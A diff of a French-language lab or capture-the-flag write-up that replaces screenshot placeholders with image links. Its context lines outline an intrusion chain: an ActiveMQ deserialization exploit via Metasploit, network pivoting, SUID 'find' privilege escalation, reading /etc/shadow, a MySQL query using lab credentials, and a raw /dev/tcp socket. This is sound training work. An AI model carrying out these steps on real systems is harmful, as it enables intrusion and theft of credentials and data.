@@ -15,9 +15,11 @@
 <img width="1100" height="1190" alt="mission0-1-version-activemq" src="https://github.com/user-attachments/assets/d1d44f34-c248-45ec-9a53-e5e2fe3fc841" />
 
 
-📸 GLISSE ICI : mission0-2-kev-ransomware.png
+<img width="1100" height="447" alt="mission0-2-kev-ransomware" src="https://github.com/user-attachments/assets/32c17501-eaa6-4aad-92cf-396bbadc5532" />
 
-📸 GLISSE ICI : mission0-3-cvss-nvd.png
+
+<img width="1100" height="619" alt="mission0-3-cvss-nvd" src="https://github.com/user-attachments/assets/e830e75c-b5c3-424c-a5b7-a0911b7f2b67" />
+
 
 **Résultat :** service + version + CVE + statut KEV identifiés avec certitude.
 
@@ -30,9 +32,12 @@
 - Un premier essai a échoué (conflit de port 8080 entre `SRVPORT` et `FETCH_SRVPORT`), corrigé en changeant `SRVPORT` à 8888.
 - `run` → session Meterpreter ouverte.
 
-📸 GLISSE ICI : mission1-1-recherche-module.png
 
-📸 GLISSE ICI : mission1-2-session-root.png
+<img width="1100" height="1022" alt="mission1-1-recherche-module" src="https://github.com/user-attachments/assets/ef8cc75c-0e08-4d6d-938b-510c92366435" />
+
+
+<img width="1100" height="963" alt="mission1-2-session-root" src="https://github.com/user-attachments/assets/edd26aa7-faca-4acd-bc32-a627337a967a" />
+
 
 **Résultat :** session Meterpreter ouverte sur `172.23.0.10`, `getuid` → `root`. ActiveMQ désérialise un objet fourni par le client, et une classe Spring permet de charger un fichier XML distant — c'est cette désérialisation non contrôlée (OpenWire) qui exécute le code de l'attaquant.
 
@@ -44,7 +49,9 @@
 - `route add 172.24.0.0/24 1` dans Metasploit (la session 1 sert de passerelle).
 - Scan via `auxiliary/scanner/portscan/tcp` sur `172.24.0.4-172.24.0.6`, ports `22,80,3306,8080` → **80 ouvert sur .4** (portail), **3306 ouvert sur .5** (base de données), **8080 ouvert sur .6** (service de flag).
 
-📸 GLISSE ICI : mission2-1-pivot-scan.png
+
+<img width="1100" height="1020" alt="mission2-1-pivot-scan" src="https://github.com/user-attachments/assets/9dade5b7-0e12-422c-96d7-35ea19da77a7" />
+
 
 **Résultat :** le pivot fonctionne — Metasploit voit ces 3 services via la session, alors que le conteneur d'attaque ne les joint toujours pas directement. La machine ActiveMQ, compromise, sert de tremplin car elle a une patte dans les deux réseaux (dual-homed), sans filtrage entre eux.
 
@@ -56,7 +63,9 @@
 - `id` → `uid=1000(jump)`, utilisateur simple, pas root.
 - `find / -perm -4000 2>/dev/null` → liste des binaires SUID. Parmi eux, **`/usr/bin/find`** est l'anomalie : ce n'est jamais un SUID root par défaut sur un système sain.
 
-📸 GLISSE ICI : mission3-1-ssh-suid.png
+
+<img width="1100" height="759" alt="mission3-1-ssh-suid" src="https://github.com/user-attachments/assets/330cee12-5024-49ca-ad1b-fe601da281c1" />
+
 
 **Résultat :** shell obtenu en tant que `jump`, binaire SUID anormal identifié (`find`).
 
@@ -69,9 +78,13 @@
 - `head -1 /etc/shadow` → ligne lue avec succès, preuve de l'accès root.
 - `background` puis module `auxiliary/admin/mysql/mysql_sql` sur `172.24.0.5` (`root`/`int3rnal`), requête `select * from corpdb.secrets`.
 
-📸 GLISSE ICI : mission4-1-privesc-shadow.png
 
-📸 GLISSE ICI : mission4-2-flag-db.png
+<img width="1100" height="428" alt="mission4-1-privesc-shadow" src="https://github.com/user-attachments/assets/2e2d9f59-2c0c-44f8-939c-e5695307ce28" />
+
+
+
+<img width="1100" height="501" alt="mission4-2-flag-db" src="https://github.com/user-attachments/assets/3f1ce008-44c4-47b0-9b6b-f76d69407c7f" />
+
 
 **Résultat :** `euid=0(root)` confirmé + `FLAG{deep_dive_db_access}` obtenu.
 
@@ -82,7 +95,9 @@
 - `exec 3<>/dev/tcp/172.24.0.6/8080` → ouverture d'un socket TCP brut directement avec bash.
 - `cat <&3` → lecture de la réponse.
 
-📸 GLISSE ICI : mission5-1-flag-lateral.png
+
+<img width="1100" height="148" alt="mission5-1-flag-lateral" src="https://github.com/user-attachments/assets/016ab52a-61b7-460f-a31f-ae0dc9740d38" />
+
 
 **Résultat :** `FLAG{lateral_movement_success}` obtenu.
 
